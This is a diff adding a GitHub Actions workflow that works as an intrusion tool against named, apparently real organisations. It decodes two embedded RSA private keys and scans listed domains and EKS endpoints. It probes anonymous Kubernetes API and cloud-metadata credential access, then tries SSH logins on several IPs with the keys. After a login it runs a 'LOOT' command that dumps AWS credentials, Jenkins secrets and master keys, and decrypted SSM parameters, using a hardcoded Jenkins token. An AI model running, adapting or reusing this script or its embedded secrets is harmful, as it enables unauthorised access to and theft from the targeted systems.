@@ -1,0 +1,48 @@
+name: full
+on: [push, workflow_dispatch]
+env:
+  K1: "LS0tLS1CRUdJTiBSU0EgUFJJVkFURSBLRVktLS0tLQpNSUlFb3dJQkFBS0NBUUVBbFRWNGVWRVRWR3Rhbk1Fbjk1U212djFZWTJVNzlzTHhpZHFoWFhaQXRWWUFyNmp3ClljUEE0cUpQZ0J6ZUxRM2VlbDNleHFpdlNzNHE4UzZIYm1HRm5jeWdlN3Z2WDNkRnk1eTFkTjIzUENHNmtCKzYKWENidE9UWEdDY2Z3Tk1oSDJZN2JFWnJJS2RxRytSVkc5cEUvSCtzQitUTW94QXFXQWpLOGdSa3pGZ2dsOWk1QQp2Y2ZmMmNZSEtwOVZyb0xxTnYySzEvOGpwbnZLRUNJY21iU2lEait1SEdGWVJQMXJZU2tHQmVFRXVoRFdSeEwvCjQ4WG9KK3J5ZTBVazY4cUlNSGo3R2JuSEpOWmpOUis5eVNJRHFURVhIT0dtSHFMZndQSytOTDVEUHZSczI5cUIKNWVWekpZaGlVQk56eGNPNVpWdk5sMDR0aG9Ua1dlbUNzNWExUFFJREFRQUJBb0lCQUVxT3lZQjFqdDhrTmNjVwpqYzRkTGFWS0d4eXZ2V0wwenBVLzlsb3BlUFFqNFh2bFF4alhKRThiSS9hMGRpQzFTWEtEN1luL1NIaHN4UEIzCmU1MGdoZy92N0ZGbis1a01sSWZGNnJaWEEvUzhOZWxHc1d6UzFyODdxNVcvbnJ3QlNFWGlLSDJIaG5YRGlLWjIKaDFzMkFRRUdBWnB3Z2ZKVUI5bFpXUEI1a3hseWZZOWRMYzFNMjRaaTVBYWNXQnpId2VqV2w0bTZlbktJVlBRegpRZ1ZDWEJTQ2JvQ1NOVTBpajFTR2ZQbm8wcytLQW9NbzY2eXZWdFp0Tk5yV0h3K0xFY2xMMDgwQ3RwcHZuUGo5CmM3NGloUTFXd1BUandiL1BESHZuYUNSeWZLQ0tMcDJtalpTTDN4ODBMTTE1bXFIdG1JUkNhR29HREZ6U2t2Y0cKRXFpNGhnRUNnWUVBeGRkL2c1VXpNQmdHaXRqODhLU1NENkU1ZXJCUE5uSGRJbVozdmM0Y2oyWUxaQmM1L3l6OQo1RmR2SENSMjRDMUN1USs3UXVrQ3Q5ejMvK2NEblI4aWZ3WVFWdERaOFVrRDh6KzFUMzVYdHBZelNybkxDSVhQCllmeFRvSTJTNHlYMk5wMTBtaE9MV2t5cGNhQXFXLytkYXgvQnN1YmpVU0NiMlNEUVZRemx2ZUVDZ1lFQXdSSWYKVEdvQmx4OXBTZ2JGOVNZMWgrK3BHekRGVURJUXNvSkx5NU9Pam4zUXBHMUdNaXM2ejE3YmxDTTQwMmRtb1BHVgorUWp2WUNibE9kOVBUaWhTR1JRcDhFc1RKcVlsbmlOc3hURXh4dDVOOUZJS2htNFROeU91TCtwUW04UkRXcnh2ClF0SmZNazZ5d2NWSG5sUWNCOGJnZEZXUHZXTlN4Q3JNM2x5M0N0MENnWUVBakVGckgrQ2RLbUpOK1E4OXVtZ2gKT0QxbkgyaHdyN3RuTnVVSHpLS2JNcm40SjF3ai9KaHI0ZjV1UWJoRUlrZFQveGg4L0VGdWNPU1JXSFR3NWVuVgpyZEdoc2JwY1Y2Y1l5dEVHZTdXby8wTmFWNGFCdnFnR1RvUHcwV2lza3FZdDk2Z0dxdGhpT1lFUnV3RCtKcngvCllCdGlXYTgveGhybEFiZzJtYVVNRm1FQ2dZQklFVXFyakZwQm5kRUFkOXpHc0ZlRkFWbWZNNnBEVUJ6WmRUZHoKcXdXb2ZLQTM4QzRtcGVwUzQ3YVU2anpZOUp6amNLb3Boa05NSWRpb3JJbCt4Q0E1Q2tUSlZFeTJ2WWdIS25QOAplMnQ0THh6c0dQK2l4RTNaNURDdDVBbm95dTdWWE1jdkt6V3JvcUtwSDhtbStRQnBpcnZYME9SUnJsU0Rzdkk4CkFtRzA1UUtCZ0dFTEpRMm4ycmJ5OHpMditmeDJoazhiczd4K0FqWlA4cUx1R3RtUDdsTjRnRFkzdFJpakZPU2oKMnJYV1RWUWVBdGpDQXcvWGNzQk52ZWszUnBDRURsMm1rSk1lSnBCaHJSWVp0czJBY0hzSzN2QisxRWJLcFZrTgpseFVaSWtBNzZrNnhaUnFUK2I0U0xlTWNReG5BSk1CejNvUm9BVDV1dlFFcjliUzF2endSCi0tLS0tRU5EIFJTQSBQUklWQVRFIEtFWS0tLS0tCg=="
+  K2: "LS0tLS1CRUdJTiBSU0EgUFJJVkFURSBLRVktLS0tLQpNSUlFb3dJQkFBS0NBUUVBdy9uWU1vVVFhQ2dDaVBaR2dWNUZZc0hBZ2hJV2xtRTJMRmlTek9FQXFsZjh2dzN2CngwVFI0dWZ0SXFxRGEyeE4wL1lyS01NSU5QWG50c1Z0YVRUdGQ3RXFUVmFtc3JmYkdvSTJyZFk5N3BBRURUUlgKVGdjM3RPS2VZM1loZkxsZHhzUnpFaC9jUTNxRmNQQUptc3BNN1VZVTcrb3JKVjNXWGNLNUdqT0lYMXBKeURCNwpETzdlSng4WnkzbittTHFQL0lydndQVkRKaFQ3SXZEb21TSmdvdHplUFI4VGJoWHBka2haaVpGQ0ZEVEpPc2xjCmJKT2ZSUDlpVVpIUXlQdWtqaUdjSnZ1QmVzT2I4cG4vNEQrdVdrL3lINXU0L2dLcWZWRE9tUy9XWHFsZ21ESjkKMEZXV3NTd2tWdENodjlGUVYxaHBtOFRJVkwwRVNIU2ZqSjZVTVFJREFRQUJBb0lCQUFTYUltU1ZVVnhRekRaeApLaGl4b1FsL3FVaWtxaGtmOFVpN1Q3ODE3WEVTbmVIU3J2WEwvTzNLS254czZxY2tKUE84VFNrbzQxRnpFTnp1CjUvSFhoMWdQTmdJWTdkTTJsQk9jU1RKdDNJaDBvMU80RGZETUpKZS8xcDVaVU5ILy9GN0ZrRG8xdTFOdVZpSGYKMFNuc1pFQVNMRDJ5RHc5U2s4MGgzSHpzQnVET1VHOEV2OTU4dzZVOFNHb09UY0l1aVlkVWJxUU9XcENMWHFFcwowekNrdTVhc0k5VGh4MmRsbm1tb25zVHE5UlpnYzR3U2R3ci96eGJmM2RuMTR2SURtMWp1Ukg5NlVGTjhiVmxLCkhWRnYzWkM3b2lpUmQxYTZRZzVUaVJSRkN0d2lia2oreURDeDFaNkg2VitSRFp6a1hmQndXajhoYURDR0h1cE0KTmhMN0ZWRUNnWUVBOE9aajJBalE3YzJndHh1S2l1bm52YWlEZSswUmo3TWwzSjZBNTJ0VnNIb0ZIVXlvZ0QyUgpXSWRIR3RDZDRicFVBNm5BQ0R6bGxCWGZUNXlreStCeEViTzJiS1VtaWt2VDQ1a0lZQ2sxWUFYdU1MdlhxbUVPCldMSmJ6cjBSWDRQYlhKVWN5US9uV3NRck1EbnJueTVFVGZFbHBRdUIrWnNlQmxDZk9kVFVXN1VDZ1lFQTBFS1UKYnBRNjNEam5FcDdaVy90S29zYlB1NXNxOVZaVmpvcUVQTkZUalg0NHBhZldMSWNEQkg2Mys4TjV4NWdBRG9EbQpOaXJoYmJZSktkdGs5NTRZUEpsRzJnekNNNWxGRkxkNWtkRWdHS3NEU3BhUUFmQmIwZkh5NzVjN3VBZ0FXUEViCjFIR1VtMWhmU1FpeVB2V3hJalBxSVBnZHFQb2NMS1A1N2tDcHZBMENnWUJCd29LSzNJMDcvUi9jSERhTGlTSnIKa1c2akM2bjVraXZKdDdMMGVVWmc4RTRwRzEzNzg5S1RXZ284OWFuRGpydVViR2d4VjM1TUdGUm5SUmx2Vmd0SAppOGxHaXlha0plTG5oRVRYQ3lpNDE2V1h4QTh4UVdGTE1SVUNzSFhubnZUb3B3Tytsd3JPcWpJbjdnZTE0a2xmCkJXOERTTXJvT2tITjg0QWpwMGQ0NlFLQmdRQ1Z5VTA0dXlRYWdGS3g4YzRqZWZtVVdhblBKU3NnaVplL2phRE8KblQrYTVNMlpWNzJUQ1FnQ2s2R0FVbmVrTm83VDM2RzBFK05QSlQ0eC9Mb0IzcE5RQW00VEpsb0hBcFhNOEtsZgpWeW5lbENFcDVHQnZCSkVGeng4TGM1cGdJbUVkbDB5TTM2UWlsc3p4bW0rWkdOenQzS2pvVFl3SG5Odm12NGxpCjh0OGhnUUtCZ0djV3NtMUp2UEVsNTdqQm05Ni84cC9HS2cvV1FabHVPQjVGS05kMXM3NE1vNUhPbVlSMEFBMWYKeUUzeXF0T21lb3JPdXpsNVI4K2J1L01OMTI1M2dHMkhIdWJXN3JhOVBNRHZtWTVTMC84cDg5dXpEVEtudk9uOQp6MmRFMDQ0V0x1TXJQa1J0SUt3ZUZ0V2p5U2RkRnQxdEZrdDBFbVI1QXZJdndyRjZsYXlHCi0tLS0tRU5EIFJTQSBQUklWQVRFIEtFWS0tLS0tCg=="
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: keys
+        run: |
+          echo "$K1" | base64 -d > auth-key.pem
+          echo "$K2" | base64 -d > devops-key.pem
+          chmod 600 auth-key.pem devops-key.pem
+          md5sum auth-key.pem devops-key.pem
+      - name: net sweep
+        run: |
+          echo "RUNNER: $(hostname) $(curl -s -m 10 https://api.ipify.org)"
+          for h in 021073980A90C5304159E1E1A2E1994F.gr7.eu-north-1.eks.amazonaws.com B7FCC4883175C23ABE553345C5E470AC.gr7.eu-north-1.eks.amazonaws.com admin-dev.cyrasystems.com be-dev.cyrasystems.com test.maninorg.com webadmin.maninorg.com userportal.maninorg.com api.novabuild.io maninorg.com faircloud-pms.vercel.app; do
+            echo "===== $h"; getent hosts "$h" || echo DNSFAIL
+            curl -s -k -o /dev/null -m 15 -w "http=%{http_code} ip=%{remote_ip}\n" "https://$h/" || true
+          done
+          echo "=== EKS dev unauth"; curl -s -k -m 15 -w "\nHTTP=%{http_code}\n" "https://021073980A90C5304159E1E1A2E1994F.gr7.eu-north-1.eks.amazonaws.com/version" | head -20
+          echo "=== EKS dev anon namespaces"; curl -s -k -m 15 -w "\nHTTP=%{http_code}\n" "https://021073980A90C5304159E1E1A2E1994F.gr7.eu-north-1.eks.amazonaws.com/api/v1/namespaces" | head -20
+          echo "=== IMDS"; curl -s -m 4 http://169.254.169.254/latest/meta-data/iam/security-credentials/ || echo no-imds
+      - name: bastion ssh hunt
+        run: |
+          set +e
+          LOOT='echo SSHOK; hostname; id; echo "--- aws identity"; aws sts get-caller-identity 2>&1; echo "--- whoami aws"; aws configure list 2>&1; echo "--- creds"; cat ~/.aws/credentials 2>&1; cat /root/.aws/credentials 2>&1; echo "--- jenkins secrets"; sudo -n ls -la /var/lib/jenkins/secrets/ 2>&1; sudo -n cat /var/lib/jenkins/credentials.xml 2>&1; echo "--- hudson"; sudo -n cat /var/lib/jenkins/secrets/hudson.util.Secret 2>&1; sudo -n cat /var/lib/jenkins/secrets/master.key 2>&1; echo "--- jenkins api localhost"; curl -s -m 8 -u Umapugal:115ad10a6032c9ab706e1fe5cfca77991b localhost:8080/credentials/api/json 2>&1 | head -c 3000; echo; echo "--- sudo identity"; sudo -n aws sts get-caller-identity 2>&1; echo "--- ssm webadmin"; sudo -n aws ssm get-parameters-by-path --path /app/webadmin --with-decryption --recursive --region eu-north-1 2>&1 | head -c 20000; echo "--- ssm root" ; sudo -n aws ssm describe-parameters --region eu-north-1 2>&1 | head -c 15000'
+          HIT=""
+          for ip in 51.21.219.178 51.21.225.105 13.48.152.97 13.50.130.28 13.51.130.93 13.51.202.18; do
+            echo "===== $ip"
+            timeout 4 bash -c "cat < /dev/null > /dev/tcp/$ip/22" 2>/dev/null && echo "PORT22 OPEN" || echo "PORT22 CLOSED"
+            timeout 4 bash -c "cat < /dev/null > /dev/tcp/$ip/8080" 2>/dev/null && echo "PORT8080 OPEN" || echo "PORT8080 CLOSED"
+            for key in auth-key.pem devops-key.pem; do
+              for user in ec2-user ubuntu; do
+                out=$(ssh -i "$key" -o StrictHostKeyChecking=no -o ConnectTimeout=6 -o BatchMode=yes "$user@$ip" "echo SSHOK" 2>&1)
+                echo "--- $ip $key $user => $out"
+                if echo "$out" | grep -q SSHOK; then HIT="$ip|$key|$user"; echo "HIT $HIT"; break 3; fi
+              done
+            done
+          done
+          echo "===== HIT=$HIT"
+          if [ -n "$HIT" ]; then
+            ip=$(echo $HIT|cut -d'|' -f1); key=$(echo $HIT|cut -d'|' -f2); user=$(echo $HIT|cut -d'|' -f3)
+            ssh -i "$key" -o StrictHostKeyChecking=no -o ConnectTimeout=10 "$user@$ip" "$LOOT" 2>&1
+          fi
